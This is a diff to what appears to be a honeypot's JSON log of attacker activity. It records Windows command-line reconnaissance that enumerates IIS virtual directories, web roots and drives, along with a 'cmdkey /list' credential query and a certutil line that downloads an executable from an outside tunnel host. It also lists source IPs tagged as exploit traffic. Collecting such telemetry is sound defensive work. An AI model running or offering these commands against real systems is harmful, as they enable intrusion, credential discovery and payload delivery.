@@ -4756,6 +4756,33 @@
       "answered_by": "canned"
     },
     {
+      "command": "(chcp 65001\u003enul \u0026 %windir%\\system32\\inetsrv\\appcmd.exe list vdir \u0026 echo ===NETFX=== \u0026 reg query \"HKLM\\SOFTWARE\\Microsoft\\NET Framework Setup\\NDP\\v4\\Full\" /v Release) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(chcp 65001\u003enul \u0026 echo ===DIRS=== \u0026 dir /b /ad \"C:\\inetpub\\wwwroot\" \u0026 echo ===FILES=== \u0026 dir /b /a-d \"C:\\inetpub\\wwwroot\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "canned"
+    },
+    {
+      "command": "(chcp 65001\u003enul \u0026 for %D in (C D E F) do @if exist %D:\\ (echo ===DRIVE:%D=== \u0026 dir /b /ad %D:\\ 2\u003e\u00261 \u0026 for %P in (wwwroot www web sites site httpdocs htdocs inetpub) do @if exist \"%D:\\%P\" (echo ===PARENT:%D:\\%P=== \u0026 dir /b /ad \"%D:\\%P\" 2\u003e\u00261))) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
+      "category": "discovery",
+      "times_seen": 2,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "canned"
+    },
+    {
       "command": "(cmdkey /list) \u003e %TEMP%\\026 2\u003e %TEMP%\\026e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
       "category": "other",
       "times_seen": 2,
@@ -42925,6 +42952,15 @@
       "answered_by": "llm"
     },
     {
+      "command": "%TEMP%\\w1d21b.cmd",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
       "command": "%TEMP%\\w20bb9.cmd",
       "category": "other",
       "times_seen": 1,
@@ -42961,6 +42997,15 @@
       "answered_by": "llm"
     },
     {
+      "command": "%TEMP%\\w2c7aa.cmd",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
       "command": "%TEMP%\\w37229.cmd",
       "category": "other",
       "times_seen": 1,
@@ -42979,7 +43024,25 @@
       "answered_by": "llm"
     },
     {
+      "command": "%TEMP%\\w4e8da.cmd",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
       "command": "%TEMP%\\w59a01.cmd",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
+      "command": "%TEMP%\\w5ab8c.cmd",
       "category": "other",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -43168,6 +43231,15 @@
       "answered_by": "llm"
     },
     {
+      "command": "%TEMP%\\wc44ef.cmd",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
       "command": "%TEMP%\\wc5b72.cmd",
       "category": "other",
       "times_seen": 1,
@@ -43223,6 +43295,15 @@
     },
     {
       "command": "%TEMP%\\wd79d6.cmd",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-21",
+      "last_seen": "2026-12-21",
+      "answered_by": "llm"
+    },
+    {
+      "command": "%TEMP%\\wd807a.cmd",
       "category": "other",
       "times_seen": 1,
       "distinct_sources": 1,
@@ -43350,33 +43431,6 @@
     {
       "command": "(certutil -f -split -urlcache https://bright-millennium-observations-summaries.trycloudflare.com/update.exe c:\\windows\\temp\\1c.exe) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo END\u003e\u003e%TEMP%\\o",
       "category": "download",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-21",
-      "last_seen": "2026-12-21",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(chcp 65001\u003enul \u0026 %windir%\\system32\\inetsrv\\appcmd.exe list vdir \u0026 echo ===NETFX=== \u0026 reg query \"HKLM\\SOFTWARE\\Microsoft\\NET Framework Setup\\NDP\\v4\\Full\" /v Release) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "discovery",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-21",
-      "last_seen": "2026-12-21",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(chcp 65001\u003enul \u0026 echo ===DIRS=== \u0026 dir /b /ad \"C:\\inetpub\\wwwroot\" \u0026 echo ===FILES=== \u0026 dir /b /a-d \"C:\\inetpub\\wwwroot\") \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "discovery",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-21",
-      "last_seen": "2026-12-21",
-      "answered_by": "canned"
-    },
-    {
-      "command": "(chcp 65001\u003enul \u0026 for %D in (C D E F) do @if exist %D:\\ (echo ===DRIVE:%D=== \u0026 dir /b /ad %D:\\ 2\u003e\u00261 \u0026 for %P in (wwwroot www web sites site httpdocs htdocs inetpub) do @if exist \"%D:\\%P\" (echo ===PARENT:%D:\\%P=== \u0026 dir /b /ad \"%D:\\%P\" 2\u003e\u00261))) \u003e %TEMP%\\o 2\u003e %TEMP%\\e \u0026 echo NEMESIIS-END\u003e\u003e%TEMP%\\o",
-      "category": "discovery",
       "times_seen": 1,
       "distinct_sources": 1,
       "first_seen": "2026-12-21",
@@ -45970,7 +46024,7 @@
     {
       "path": "C:\\inetpub\\wwwroot",
       "kind": "web roots (listed)",
-      "times_requested": 16,
+      "times_requested": 18,
       "distinct_sources": 1,
       "first_seen": "2026-12-15",
       "last_seen": "2026-12-21"
@@ -46750,7 +46804,7 @@
       "ip": "128.14.224.248",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-21",
-      "requests": 1086,
+      "requests": 1128,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -47014,7 +47068,7 @@
       "ip": "146.70.117.62",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-21",
-      "requests": 11021,
+      "requests": 12475,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -48966,7 +49020,7 @@
       "ip": "38.60.205.44",
       "first_seen": "2026-12-21",
       "last_seen": "2026-12-21",
-      "requests": 9,
+      "requests": 18,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -49189,7 +49243,7 @@
       "ip": "46.19.143.117",
       "first_seen": "2026-12-21",
       "last_seen": "2026-12-21",
-      "requests": 63,
+      "requests": 123,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-exploit"
@@ -49351,7 +49405,7 @@
       "ip": "5.161.209.246",
       "first_seen": "2026-12-21",
       "last_seen": "2026-12-21",
-      "requests": 396,
+      "requests": 462,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/46.0.2486.0 Safari/537.36 Edge/13.10586"
